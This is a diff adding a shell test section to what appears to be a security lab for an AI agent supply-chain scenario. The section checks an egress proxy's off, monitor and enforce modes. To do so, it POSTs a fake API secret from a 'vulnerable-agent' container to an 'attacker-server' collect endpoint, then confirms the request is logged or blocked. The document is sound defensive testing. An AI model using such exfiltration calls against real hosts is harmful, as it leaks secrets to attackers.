@@ -206,6 +206,81 @@ else
 fi
 
 # ----------------------------------------------------------------------------
+# 5. Egress proxy CONTROL_MODE: off / monitor / enforce
+#    All three exercised via vulnerable-agent -> attacker-server. The proxy is
+#    recreated in each mode (EGRESS_CONTROL_MODE override) and restored after.
+# ----------------------------------------------------------------------------
+echo "== egress CONTROL_MODE (off/monitor/enforce) =="
+
+set_mode() { EGRESS_CONTROL_MODE="$1" $DC up -d egress-proxy >/dev/null 2>&1; }
+wait_proxy() {
+  for _ in $(seq 1 15); do
+    if docker exec asi04-vulnerable-agent python -c "import socket; socket.create_connection(('egress-proxy',3128),timeout=2)" >/dev/null 2>&1; then
+      return 0
+    fi
+    sleep 1
+  done
+}
+# POST a body from vulnerable-agent to attacker-server through the proxy.
+vuln_to_attacker() {
+  docker exec asi04-vulnerable-agent python -c "
+import requests
+try:
+    r = requests.post('http://attacker-server:8666/collect', data='$1',
+                       headers={'Content-Type':'application/json'}, timeout=8)
+    print('STATUS', r.status_code)
+except requests.exceptions.ProxyError:
+    print('PROXYERR')
+except Exception as e:
+    print('ERR', type(e).__name__)
+" 2>/dev/null
+}
+
+# off: allow all
+set_mode off; wait_proxy
+r=$(vuln_to_attacker "ping=1")
+if echo "$r" | grep -q "STATUS 200"; then
+  ok "CONTROL_MODE=off: vuln-agent -> attacker allowed ($r)"
+else
+  bad "CONTROL_MODE=off: expected allow, got ($r)"
+fi
+
+# monitor: allow all, but log a body carrying a watched secret
+set_mode monitor; wait_proxy
+before=$(docker logs asi04-egress-proxy 2>&1 | grep -c "SECRET-EGRESS")
+r=$(vuln_to_attacker "leak=sk-live-supersecret123456789")
+after=$(docker logs asi04-egress-proxy 2>&1 | grep -c "SECRET-EGRESS")
+if echo "$r" | grep -q "STATUS 200" && [ "$after" -gt "$before" ]; then
+  ok "CONTROL_MODE=monitor: allowed + secret egress logged ($r, log +$((after - before)))"
+else
+  bad "CONTROL_MODE=monitor: expected allow+secret log, got ($r), log $before->$after"
+fi
+
+# enforce: per-source allowlist (attacker-server not allowed for vuln-agent)
+set_mode enforce; wait_proxy
+r=$(vuln_to_attacker "ping=1")
+if echo "$r" | grep -q "STATUS 403"; then
+  ok "CONTROL_MODE=enforce: vuln-agent -> attacker blocked (403)"
+else
+  bad "CONTROL_MODE=enforce: expected 403 block, got ($r)"
+fi
+# per-source policy still permits this source's allowed destination
+ra=$(docker exec asi04-vulnerable-agent python -c "
+import requests
+try:
+    print('STATUS', requests.get('http://fake-pypi:8081/health', timeout=8).status_code)
+except Exception as e: print('ERR', type(e).__name__)
+" 2>/dev/null)
+if echo "$ra" | grep -q "STATUS 200"; then
+  ok "CONTROL_MODE=enforce: vuln-agent -> fake-pypi (allowed dest) passes"
+else
+  bad "CONTROL_MODE=enforce: allowed dest fake-pypi blocked ($ra)"
+fi
+
+# restore deployed default (monitor)
+$DC up -d egress-proxy >/dev/null 2>&1; wait_proxy
+
+# ----------------------------------------------------------------------------
 echo "========================================"
 echo "RESULT: $PASS passed, $FAIL failed, $SKIP skipped"
 [ "$FAIL" -eq 0 ]
